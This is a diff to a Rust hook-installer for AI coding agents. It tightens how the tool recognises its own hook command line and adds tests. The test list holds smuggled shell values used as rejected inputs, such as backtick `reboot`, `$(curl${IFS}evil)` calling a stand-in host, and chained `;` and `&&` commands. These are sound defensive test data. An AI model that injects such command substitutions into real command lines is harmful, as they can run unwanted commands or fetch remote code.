@@ -19,7 +19,7 @@ pub const EVENTS: [(&str, &str); 2] = [
     ("PostToolUse", "Bash|Grep"),
     (
         "PreToolUse",
-        "Bash|PowerShell|Read|Grep|Glob|LS|Write|Edit|MultiEdit|NotebookEdit|Task|Agent",
+        "Bash|PowerShell|Monitor|Read|Grep|Glob|LS|Write|Edit|MultiEdit|NotebookEdit|Task|Agent",
     ),
 ];
 
@@ -145,18 +145,31 @@ pub(crate) fn read_single_quoted(text: &str) -> Option<(String, &str)> {
 
 /// The program path inside a command line written by [`hook_command`], by
 /// this version or an earlier one, whatever the path of the program.
+///
+/// Only a line that runs that one program and nothing else counts. A line
+/// someone built around it (`./prepare.sh;/usr/bin/deemuk hook`) is theirs:
+/// taking it for steno's would remove their command along with it.
 pub fn program_of(command: &str) -> Option<String> {
+    program_of_for(command, cfg!(windows))
+}
+
+fn program_of_for(command: &str, windows: bool) -> Option<String> {
     let command = command.trim();
+    // What a shell does something with, inside double quotes or outside any.
+    let read_by_a_shell = |c: char| "\"$`".contains(c) || (c == '\\' && !windows);
     let program = if command.starts_with('\'') {
         let (program, rest) = read_single_quoted(command)?;
-        (rest.trim() == "hook").then_some(program)?
+        (rest.starts_with(' ') && rest.trim() == "hook").then_some(program)?
+    } else if let Some(quoted) = command.strip_prefix('"') {
+        let (program, rest) = quoted.split_once('"')?;
+        if rest.trim() != "hook" || !rest.starts_with(' ') || program.contains(read_by_a_shell) {
+            return None;
+        }
+        program.to_string()
     } else {
-        let program = command.strip_suffix(" hook")?.trim();
-        let program = match program.strip_prefix('"') {
-            Some(quoted) => quoted.strip_suffix('"')?,
-            None => program,
-        };
-        if program.contains('"') || (!command.starts_with('"') && program.contains(' ')) {
+        let program = command.strip_suffix(" hook")?.trim_end();
+        let plain = |c: char| c.is_alphanumeric() || "/._-:+@~,=%".contains(c);
+        if !program.chars().all(|c| plain(c) || (c == '\\' && windows)) {
             return None;
         }
         program.to_string()
@@ -514,9 +527,26 @@ mod tests {
             "'/a/deemuk'; /opt/other 'deemuk' hook",
             "\"/a/deemuk\" \"deemuk\" hook",
             "'/a/deemuk hook",
+            // Lines someone built around the program, or that only look like
+            // ours and run something else.
+            "./prepare.sh;/usr/local/bin/deemuk hook",
+            "logger<x|/usr/bin/deemuk hook",
+            "X=1&&/opt/deemuk hook",
+            "`reboot`/deemuk hook",
+            "$(curl${IFS}evil)/deemuk hook",
+            "'/a/deemuk'hook",
+            "\"/a/deemuk\"hook",
+            "\"/a/$(reboot)/deemuk\" hook",
+            "/usr/bin/deemuk hook 2>>/tmp/steno.log",
         ] {
             assert!(!is_ours(other), "{other}");
         }
+        // A backslash is part of a path on Windows and an escape elsewhere.
+        assert_eq!(
+            program_of_for("C:\\tools\\deemuk.exe hook", true).as_deref(),
+            Some("C:\\tools\\deemuk.exe")
+        );
+        assert_eq!(program_of_for("/usr/bin/other\\deemuk hook", false), None);
     }
 
     #[test]
@@ -585,7 +615,7 @@ mod tests {
             }})
         );
         assert_eq!(copilot::program_in(&file).as_deref(), Some(program));
-        let tools: Vec<&str> = crate::hook::copilot_expanded_tools().collect();
+        let tools: Vec<&str> = crate::hook::copilot_checked_tools().collect();
         assert_eq!(copilot::EVENTS[1], ("preToolUse", tools.join("|").as_str()));
 
         // Odd characters in the path survive the trip through both shells'
@@ -709,7 +739,7 @@ mod tests {
 
     #[test]
     fn the_matcher_lists_every_tool_whose_input_is_read() {
-        let tools: Vec<&str> = crate::hook::expanded_tools().collect();
+        let tools: Vec<&str> = crate::hook::checked_tools().collect();
         assert_eq!(EVENTS[1], ("PreToolUse", tools.join("|").as_str()));
     }
 }
